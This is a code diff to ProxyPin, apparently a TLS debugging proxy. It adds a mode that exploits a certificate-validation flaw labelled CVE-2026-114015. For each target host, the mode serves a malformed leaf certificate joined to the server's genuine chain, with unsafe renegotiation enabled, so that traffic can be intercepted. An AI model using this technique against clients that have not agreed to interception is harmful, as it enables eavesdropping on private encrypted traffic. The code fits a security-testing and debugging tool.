@@ -29,6 +29,7 @@ import 'package:proxypin/utils/lang.dart';
 
 import 'cache.dart';
 import 'cert/basic_constraints.dart';
+import 'cert/boringfail.dart';
 import 'cert/cert_data.dart';
 import 'cert/emudhra.dart';
 import 'cert/extension.dart';
@@ -54,6 +55,15 @@ class CertificateManager {
   /// 已把远程证书应用到哪些 host+签名链上下文；远程证书数据本身仍按 host 共享。
   static final Set<String> _remoteCertApplied = {};
 
+  /// CVE-2026-114015 模式下失败的 host+端口；避免每次握手都重复超时拉取。
+  static final Set<String> _boringfailFailed = {};
+
+  /// 正在生成中的 CVE-2026-114015 证书上下文，按 host+端口合并并发请求。
+  static final Map<String, Future<SecurityContext?>> _boringfailInFlight = {};
+
+  /// CVE-2026-114015 畸形叶子证书使用的进程级私钥(独立于普通 CA)。
+  static AsymmetricKeyPair? _boringfailKeyPair;
+
   /// 服务端密钥
   static AsymmetricKeyPair _serverKeyPair = CryptoUtils.generateRSAKeyPair();
 
@@ -74,26 +84,36 @@ class CertificateManager {
   static Completer<void> _initializationCompleter = Completer<void>();
 
   /// 获取已缓存的 TLS 上下文；[chainId] 为本次连接解析出的固定兼容链，null 表示普通 CA。
-  static SecurityContext? get(String host, {String? chainId}) {
-    return _certificateMap[_cacheKey(host, EmudhraChains.byId(chainId)?.id)];
+  /// [boringfail] 为 true 时返回 CVE-2026-114015 的畸形叶子上下文(按 host+端口隔离)。
+  static SecurityContext? get(String host, {String? chainId, bool boringfail = false, int port = 443}) {
+    return _certificateMap[_cacheKey(host, EmudhraChains.byId(chainId)?.id, boringfail: boringfail, port: port)];
   }
 
   static X509CertificateData? get caCert => _caCert;
 
   /// 不同签名链的叶子和私钥上下文必须分开缓存，不能跨连接复用。
-  static String _cacheKey(String host, String? chainId) => '${chainId ?? 'normal'}::$host';
+  static String _cacheKey(String host, String? chainId, {bool boringfail = false, int port = 443}) =>
+      boringfail ? 'boringfail:$port::$host' : '${chainId ?? 'normal'}::$host';
 
   /// 清除缓存
   static void cleanCache() {
     _certificateMap.clear();
     _remoteCertMap.clear();
     _remoteCertApplied.clear();
+    _boringfailFailed.clear();
+    _boringfailInFlight.clear();
   }
 
   /// 获取域名自签名证书；[chainId] 必须是本次连接在握手前解析出的固定兼容链。
-  static Future<SecurityContext> getCertificateContext(String host, {String? chainId}) async {
-    var legacy = EmudhraChains.byId(chainId);
-    var cacheKey = _cacheKey(host, legacy?.id);
+  static Future<SecurityContext> getCertificateContext(
+    String host, {
+    String? chainId,
+    bool boringfail = false,
+    int port = 443,
+  }) async {
+    var normalizedHost = boringfail ? BoringfailCert.normalizeHost(host) : host;
+    var legacy = boringfail ? null : EmudhraChains.byId(chainId);
+    var cacheKey = _cacheKey(normalizedHost, legacy?.id, boringfail: boringfail, port: port);
     SecurityContext? securityContext = _certificateMap[cacheKey];
     if (securityContext != null) {
       return securityContext;
@@ -103,7 +123,72 @@ class CertificateManager {
       await initCAConfig();
     }
 
-    return _createSecurityContext(host, legacy: legacy, remoteCert: _remoteCertMap[host]);
+    if (boringfail) {
+      var malformed = await _getBoringfailContext(normalizedHost, port, cacheKey);
+      if (malformed != null) {
+        return malformed;
+      }
+      // 拉取或构建失败时回退普通 ProxyPin CA，与 mitmproxy 的行为保持一致。
+      var normalContext = _certificateMap[_cacheKey(normalizedHost, null)];
+      if (normalContext != null) {
+        return normalContext;
+      }
+    }
+
+    return _createSecurityContext(normalizedHost, legacy: legacy, remoteCert: _remoteCertMap[normalizedHost]);
+  }
+
+  /// 获取或构建 CVE-2026-114015 的 TLS 上下文；失败返回 null 并负缓存该 host+端口。
+  static Future<SecurityContext?> _getBoringfailContext(String host, int port, String cacheKey) {
+    if (_boringfailFailed.contains(cacheKey)) {
+      return Future.value(null);
+    }
+    var inFlight = _boringfailInFlight[cacheKey];
+    if (inFlight != null) {
+      return inFlight;
+    }
+    var future = _loadBoringfailContext(host, port, cacheKey);
+    _boringfailInFlight[cacheKey] = future;
+    return future;
+  }
+
+  static Future<SecurityContext?> _loadBoringfailContext(String host, int port, String cacheKey) async {
+    try {
+      var context = await _createBoringfailContext(host, port);
+      _certificateMap[cacheKey] = context;
+      return context;
+    } catch (e, t) {
+      logger.w('CVE-2026-114015 setup failed for $host: $e', error: e, stackTrace: t);
+      _boringfailFailed.add(cacheKey);
+      return null;
+    } finally {
+      _boringfailInFlight.remove(cacheKey);
+    }
+  }
+
+  static Future<SecurityContext> _createBoringfailContext(String host, int port) async {
+    if (host.isEmpty) {
+      throw ArgumentError('empty host name');
+    }
+    var keyPair = _boringfailKeyPair ??= CryptoUtils.generateRSAKeyPair();
+    var publicKey = keyPair.publicKey as RSAPublicKey;
+    var privateKey = keyPair.privateKey as RSAPrivateKey;
+    var leafPem = BoringfailCert.buildMalformedLeafPem(
+      host,
+      template: _caCert!,
+      publicKey: publicKey,
+      privateKey: privateKey,
+    );
+    var genuineChainPem = await BoringfailCert.fetchGenuineChainPem(host, port: port);
+    var chainPem = '$leafPem\n$genuineChainPem';
+    var privateKeyPem = CryptoUtils.encodeRSAPrivateKeyToPemPkcs1(privateKey);
+
+    var context = SecurityContext(withTrustedRoots: true)
+      ..useCertificateChainBytes(chainPem.codeUnits)
+      ..allowLegacyUnsafeRenegotiation = true
+      ..usePrivateKeyBytes(privateKeyPem.codeUnits);
+    logger.d('CVE-2026-114015 intercepting $host:$port with malformed-leaf chain');
+    return context;
   }
 
   /// ssl验证失败时, 根据远程服务器真实证书重新生成叶子证书并刷新缓存
